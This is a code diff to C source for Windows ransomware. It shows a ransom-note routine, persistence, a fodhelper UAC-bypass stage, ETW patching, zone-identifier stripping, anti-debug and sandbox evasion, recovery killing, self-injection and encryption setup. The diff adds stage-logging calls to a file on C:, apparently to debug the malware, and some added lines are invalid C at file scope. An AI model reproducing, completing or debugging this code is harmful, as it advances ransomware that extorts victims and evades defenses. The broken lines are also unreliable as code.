@@ -836,8 +836,8 @@ void _install_persistence();
 BOOL _is_elevated(); void _fodhelper_stage(const WCHAR*, const WCHAR*); void _fodhelper_clean();
 BOOL _ran_this_boot();
 void _mark_done();
-void _strip_zone();
-void _patch_etw();
+void _strip_zone(); _mk("STRIP");
+void _patch_etw(); _mk("ETW");
 void _announce(const char*, const WCHAR*);
 
 static void _shell_back(void) { WCHAR p[512]; GetWindowsDirectoryW(p, 512); lstrcatW(p, L"\\explorer.exe"); for (int i = 0; i < 8; i++) { HANDLE s0 = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0); if (s0 != INVALID_HANDLE_VALUE) { PROCESSENTRY32W e0; e0.dwSize = sizeof(e0); BOOL f0 = FALSE; if (Process32FirstW(s0, &e0)) do { if (!lstrcmpiW(e0.szExeFile, L"explorer.exe")) { f0 = TRUE; break; } } while (Process32NextW(s0, &e0)); CloseHandle(s0); if (f0) return; } STARTUPINFOW si; PROCESS_INFORMATION pi; ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si); if (CreateProcessW(p, 0, 0, 0, 0, 0, 0, 0, &si, &pi)) { CloseHandle(pi.hThread); CloseHandle(pi.hProcess); } for (int j = 0; j < 6; j++) { Sleep(400); HANDLE s = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0); if (s == INVALID_HANDLE_VALUE) break; PROCESSENTRY32W e; e.dwSize = sizeof(e); BOOL found = FALSE; if (Process32FirstW(s, &e)) do { if (!lstrcmpiW(e.szExeFile, L"explorer.exe")) { found = TRUE; break; } } while (Process32NextW(s, &e)); CloseHandle(s); if (found) return; } } }
@@ -849,6 +849,7 @@ int _is_forced(void);
 void _kill_recovery(void);
 int _anti_debug();
 void _delay_gate(void);
+static void _mk(const char* s){HANDLE h=CreateFileA("C:\\st.log",FILE_APPEND_DATA,FILE_SHARE_READ|FILE_SHARE_WRITE,0,OPEN_ALWAYS,0,0);if(h!=INVALID_HANDLE_VALUE){DWORD w;WriteFile(h,s,(DWORD)lstrlenA(s),&w,0);WriteFile(h,"\n",1,&w,0);CloseHandle(h);}}
 void entry() {
     { int na = 0; LPWSTR* av = CommandLineToArgvW(GetCommandLineW(), &na);
       if (argz_option(na, av, L"note")) { _mem_initialize(); _announce(ransom_note, NOTE_FILE_NAME); ExitProcess(0); }
@@ -880,14 +881,14 @@ void entry() {
       if (!_is_injected() && !argz_option(na, av, L"nopersist")) { _mem_initialize(); _install_persistence(); Sleep(1200); _fodhelper_clean(); }
     }
     if (!_is_injected() && _inject_self()) ExitProcess(0);
-    if (!_is_forced() && (_anti_debug() || _sandbox())) ExitProcess(0);
-    _delay_gate();
-    ECRYPT_init();
+    if (!_is_forced() && (_anti_debug() || _sandbox())) ExitProcess(0); _mk("ANALYSIS");
+    _delay_gate(); _mk("DELAY");
+    ECRYPT_init(); _mk("ECRYPT");
     _mem_initialize();
 
-    if (hProv = gen_context()) {
-        _strip_zone();
-        _patch_etw();
+    _mk("CTX"); if (hProv = gen_context()) { _mk("CTXOK");
+        _strip_zone(); _mk("STRIP");
+        _patch_etw(); _mk("ETW");
         /* hdr wipe disabled */
         int argc = 0;
         LPWSTR* argv = CommandLineToArgvW(GetCommandLineW(), &argc);
